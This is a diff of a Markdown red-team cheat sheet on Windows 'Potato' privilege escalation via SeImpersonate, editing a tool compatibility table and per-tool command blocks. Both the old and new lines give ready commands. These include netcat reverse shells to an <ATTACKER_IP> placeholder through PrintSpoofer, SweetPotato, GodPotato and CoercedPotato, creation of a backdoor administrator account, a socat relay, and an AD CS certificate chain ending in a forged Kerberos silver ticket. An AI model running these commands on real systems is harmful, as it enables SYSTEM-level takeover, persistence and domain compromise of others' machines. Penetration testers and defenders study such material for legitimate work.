@@ -120,47 +120,97 @@ sc query RasMan
 | **RasManPotato** | RasMan RPC | Win 10+, Server 2016+ (`SeImpersonate`, `RasMan` running; works if Spooler & EFS disabled) |
 | **AppxPotato** | `AppXSvc` Deployment Service | Win 10 / 11 Desktop editions (`SeImpersonate`; `AppXSvc` disabled on Server) |
 | **SigmaPotato** | Modern RPC reflection | Win 11, Server 2022 (`SeImpersonate`) |
-| **MultiPotato / CandyPotato / BravePotato / DeadPotato** | Multi-trigger / DCOM / Task Scheduler | OS/service dependent (`SeImpersonate`; `GenericPotato` = custom HTTP/NamedPipe harness) |
-| **JuicyPotato / RottenPotato / HotPotato** | COM CLSID / NBNS+WPAD NTLM reflection (`MS16-075`) | Legacy only: Win 7/8/10 ≤1803, Server 2008–2016 (`SeImpersonate` + valid OS CLSID + DCOM) |
+| **GenericPotato** | Configurable HTTP or named-pipe listener | A harness, not a universal escalation; outcome depends on a compatible coercion path and privileged client |
+| **CoercedPotato** | RPC coercion families (including EFSRPC / RPRN) | Coercion alone does not grant a token; impact depends on the reachable service and authentication path |
+| **MultiPotato / CandyPotato / BravePotato / DeadPotato** | Multi-trigger / DCOM / Task Scheduler | OS/service dependent (`SeImpersonate`) |
+| **HotPotato** | NBNS/WPAD spoofing and HTTP-to-SMB NTLM relay | Historical; patched by MS16-075 and not a modern Windows option |
+| **RottenPotato** | DCOM/RPC activation and token impersonation | Legacy; superseded on current Windows builds |
+| **LonelyPotato** | Deprecated RottenPotato-derived approach | Historical reference only; prefer maintained, version-appropriate mitigations and tooling |
+| **JuicyPotato** | COM activation with a CLSID | Legacy only: older Windows builds (generally pre-Windows 10 1809 / Server 2019); compatibility depends on build and service configuration |
+| **CertPotato** | Kerberos delegation and AD CS certificate abuse | Domain-level AD CS chain, not local pipe impersonation; see [AD CS templates](../ad/adcs-templates.md) and [AD CS relay](../ad/adcs-relay-and-ca.md) |
 | **LocalPotato (`CVE-2023-21746`)** | Storage Broker COM NTLM reflection | **Unpatched pre-Jan 2023 (`pre-KB5022282`)**; no `SeImpersonate` needed |
 | **ADCSCoercePotato** | Coerce machine -> ADCS HTTP | Domain-joined with unpatched ADCS HTTP Web Enrollment (`ESC8` precondition + `SeImpersonate`) |
 | **RemotePotato0** | Cross-session DCOM NTLM capture | Requires elevated/SYSTEM + another active user session + outbound `TCP 135` to `socat` |
-| **CertPotato** | `Rubeus tgtdeleg` -> ADCS cert -> Silver Ticket | **ADCS attack chain** (not a local `SeImpersonate` potato): needs domain user + vulnerable Machine/User ADCS template |
 
-### Common Potato Commands
+These names cover different mechanisms and are not interchangeable. Build, patch level, service state, domain configuration, and available privileges determine whether a technique is applicable; treat legacy tools as historical context, not a compatibility guarantee.
+
+### Common Commands
+
+#### JuicyPotato (Pre-2019)
 
 ```cmd
-:: GodPotato (recommended modern default)
-.\GodPotato.exe -cmd "cmd /c whoami"
-.\GodPotato.exe -cmd "cmd /c net user <BACKDOOR_USER> <PASSWORD> /add && net localgroup administrators <BACKDOOR_USER> /add"
-.\GodPotato.exe -cmd "powershell -enc <BASE64_PAYLOAD>"
-
-:: PrintSpoofer (when Spooler is running)
-.\PrintSpoofer.exe -i -c cmd.exe
-.\PrintSpoofer.exe -c "nc.exe <ATTACKER_IP> 4444 -e cmd"
-
-:: JuicyPotatoNG & SweetPotato & EfsPotato / PetitPotato
-.\JuicyPotatoNG.exe -t * -p C:\Windows\System32\cmd.exe -l 1337
-.\SweetPotato.exe -p C:\Windows\Temp\shell.exe -e EfsRpc
-.\SweetPotato.exe -p C:\Windows\Temp\shell.exe -e PrintSpoofer
-.\EfsPotato.exe "whoami"
-.\PetitPotato.exe <PIPE_NAME> "cmd /c whoami"
-
-:: GenericPotato (HTTP or Named Pipe listener)
-.\GenericPotato.exe -e HTTP -l 8000
-.\GenericPotato.exe -e NamedPipe -l 9999
-
-:: JuicyPotato (Pre-Win10 1809 / Server 2016 — find CLSIDs via HKLM:\SOFTWARE\Classes\CLSID\*)
-.\JuicyPotato.exe -l 1337 -p C:\Windows\Temp\shell.exe -c {e60687f7-01a1-40aa-86ac-db1cbf673334} -t *
+.\JuicyPotato.exe -l 1337 -p C:\Windows\System32\cmd.exe -t *
+.\JuicyPotato.exe -l 1337 -p C:\shell.exe -c {e60687f7-01a1-40aa-86ac-db1cbf673334} -t *
 ```
 
+#### SweetPotato
+
+```cmd
+.\SweetPotato.exe -p nc.exe -a "<ATTACKER_IP> 4444 -e cmd" -e WinRM
+.\SweetPotato.exe -p cmd.exe -e EfsRpc
+```
+
+#### PrintSpoofer
+
+```cmd
+.\PrintSpoofer.exe -i -c cmd.exe
+.\PrintSpoofer.exe -c "nc.exe <ATTACKER_IP> 4444 -e cmd"
+```
+
+#### RoguePotato
+
 ```bash
-# RoguePotato attacker relay + target execution
+# On attacker machine
 socat tcp-listen:135,reuseaddr,fork tcp:<VICTIM_IP>:9999
 ```
 
 ```cmd
-.\RoguePotato.exe -r <ATTACKER_IP> -e "cmd /c net user <BACKDOOR_USER> <PASSWORD> /add" -l 9999
+.\RoguePotato.exe -r <ATTACKER_IP> -e "cmd /c net user <USERNAME> <PASSWORD> /add" -l 9999
+```
+
+#### GenericPotato
+
+```cmd
+.\GenericPotato.exe -e HTTP -l 8000
+.\GenericPotato.exe -e NamedPipe -l 9999
+```
+
+#### JuicyPotatoNG
+
+```cmd
+.\JuicyPotatoNG.exe -p C:\Windows\System32\cmd.exe -t *
+.\JuicyPotatoNG.exe -p C:\Windows\System32\powershell.exe -t * -l 1337
+```
+
+#### GodPotato
+
+```cmd
+.\GodPotato.exe -cmd "cmd /c whoami"
+.\GodPotato.exe -cmd "cmd /c net user <USERNAME> <PASSWORD> /add && net localgroup administrators <USERNAME> /add"
+.\GodPotato.exe -cmd "cmd /c nc.exe <ATTACKER_IP> 4444 -e cmd"
+```
+
+#### CoercedPotato
+
+```cmd
+.\CoercedPotato.exe -c whoami
+.\CoercedPotato.exe -c "nc.exe <ATTACKER_IP> 4444 -e cmd"
+```
+
+#### CertPotato (ADCS)
+
+```cmd
+.\Rubeus.exe tgtdeleg /nowrap
+```
+
+```bash
+echo "<base64_ticket>" | base64 -d > ticket.kirbi
+impacket-ticketConverter ticket.kirbi ticket.ccache
+export KRB5CCNAME=ticket.ccache
+
+certipy req -k -target <CA_HOST> -ca <CA_NAME> -template Machine
+certipy auth -pfx machine.pfx -no-save
+impacket-ticketer -domain '<DOMAIN>' -domain-sid <SID> -spn 'cifs/<TARGET_HOST>' -nthash <NT_HASH> '<USERNAME>'
 ```
 
 #### Troubleshooting Potatoes
@@ -174,20 +224,9 @@ socat tcp-listen:135,reuseaddr,fork tcp:<VICTIM_IP>:9999
 | `LocalPotato` fails | Target patched (`KB5022282+`) | Pivot to non-token PrivEsc or service account |
 | `AppxPotato` fails on Server | `AppXSvc` absent on Server SKUs | Use `GodPotato` / `RasManPotato` |
 
-#### `CertPotato` (ADCS Chain, Not Local Pipe Impersonation)
+#### `CertPotato` (AD CS Chain, Not Local Pipe Impersonation)
 
-```cmd
-.\Rubeus.exe tgtdeleg /nowrap
-```
-
-```bash
-echo '<BASE64_KIRBI>' | base64 -d > ticket.kirbi
-impacket-ticketConverter ticket.kirbi ticket.ccache
-export KRB5CCNAME=ticket.ccache
-certipy req -k -target <CA_HOST> -ca '<CA_NAME>' -template Machine
-certipy auth -pfx '<TARGET_COMPUTER>.pfx' -no-save
-impacket-ticketer -domain '<DOMAIN>' -domain-sid <DOMAIN_SID> -spn 'cifs/<TARGET_FQDN>' -nthash <NT_HASH> '<USERNAME>'
-```
+This is a domain-level Kerberos and AD CS technique, not a local Potato variant. Use the read-only CA availability check above; for AD CS prerequisites and defensive context, see [AD CS templates](../ad/adcs-templates.md) and [AD CS relay](../ad/adcs-relay-and-ca.md).
 
 ---
 
